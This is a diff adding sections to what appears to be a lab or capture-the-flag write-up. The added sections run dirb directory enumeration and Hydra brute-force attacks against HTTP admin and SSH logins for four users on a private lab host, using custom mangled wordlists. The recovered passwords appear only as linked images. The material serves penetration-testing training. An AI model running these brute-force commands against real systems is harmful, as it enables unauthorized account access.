@@ -56,3 +56,63 @@ The Custom Wordlist Generator(cewl) included in Kali, crawls websites and create
         * Since I customized my wordlist I don't think an acronym has any shot of being the password used
         * 
 `rsmangler --file bilbo.txt --output biblo-mangled.txt -m 9 -x 12  -e -i --allow-duplicates --a -s
+
+## Dirb
+`dirb http://10.0.5.21`
+<img width="732" height="449" alt="image" src="https://github.com/user-attachments/assets/4947da22-25c4-46c6-8208-ed892beb3902" />
+
+**Found:** 
+    * `/admin` -> Brings you to a sign-in popup
+    * `/bios/` -> Brings you to the bios page
+    * `/categories/` -> Brings you to a blank Categories page
+    * `/tags/` -> Brings you to a blank tags page
+    * `/bios/page/` -> Index page for /bios/page
+    * /categories/index.html -> Nothing Burger
+    * /tags/index.html -> Nothing Burger
+
+**If you disable recursion you find different ones**
+`dirb http://10.0.5.21 -r`
+
+**Found:**
+     * `/admin/` -> The admin page we found above
+     * `/cgi-bin/` -> Forbidden to access
+     * `/index.html` -> Recent Bios Page
+     * `/sitemap.xml` -> Sitemap
+
+## Cracking the http password
+I'm going to use Hydra.
+1. Cracking Bilbo<br>
+`hydra -l bilbo -P bilbo-mangled.txt -t 3 http-post://10.0.5.21/admin`
+    > <details><summary>Password</summary><img width="898" height="196" alt="image" src="https://github.com/user-attachments/assets/b7b8bd69-09d6-4265-895c-c0710c33e893" /></details>
+
+2. Cracking Pippin<br>
+`hydra -l pippin -P pippin-mangled.txt -t 3 http-post://10.0.5.21/admin`
+    > <details><summary>Password</summary><img width="898" height="196" alt="image" src="https://github.com/user-attachments/assets/2f4d40fc-88a1-4fe7-9c10-f1b5a503a4f6" /></details>
+
+3. Cracking Frodo<br>
+`hydra -l Frodo -P frodo-mangled.txt -t 3 http-post://10.0.5.21/admin`
+    > <details><summary>Password</summary><img width="898" height="196" alt="image" src="https://github.com/user-attachments/assets/1d703f7b-c364-44d1-b866-338f8eb717fd" /></details>
+
+4. Cracking Samwise<br>
+`hydra -l Samwise -P samwise-mangled.txt -t 3 http-post://10.0.5.21/admin`
+    > <details><summary>Password</summary><img width="898" height="196" alt="image" src="https://github.com/user-attachments/assets/a97cd417-9ca0-48b5-b5bc-16754e24e649" /></details>
+
+## Cracking SSH password
+I'm going to use Hydra.
+1. Cracking Bilbo<br>
+`hydra -l bilbo.baggins -P bilbo-mangled.txt -t 3 10.0.5.21 ssh`
+    > <details><summary>Password</summary><img width="907" height="279" alt="image" src="https://github.com/user-attachments/assets/150ad7c6-1d28-42ca-8bb4-92b1acf7f827" /></details>
+
+2. Cracking Pippin<br>
+`hydra -l peregrin.took -P pippin-mangled.txt -t 3 10.0.5.21 ssh`
+    > <details><summary>Password</summary><img width="855" height="451" alt="image" src="https://github.com/user-attachments/assets/4c4c57c6-4aa2-413b-b7b0-410cf6b7acc6" /></details>
+
+3. Cracking Frodo<br>
+`hydra -l frodo.baggins -P frodo-mangled.txt -t 3 10.0.5.21 ssh`
+    > <details><summary>Password</summary>
+<img width="857" height="514" alt="image" src="https://github.com/user-attachments/assets/77ca9d99-a521-4b04-a01a-d79d48266ed0" /></details>
+
+4. Cracking Samwise<br>
+`hydra -l samwise.gamgee -P samwise-mangled.txt -t 3 10.0.5.21 ssh`
+    > <details><summary>Password</summary><img width="815" height="288" alt="image" src="https://github.com/user-attachments/assets/b29e059b-77f5-42af-954f-446ed41c315f" /></details>
+
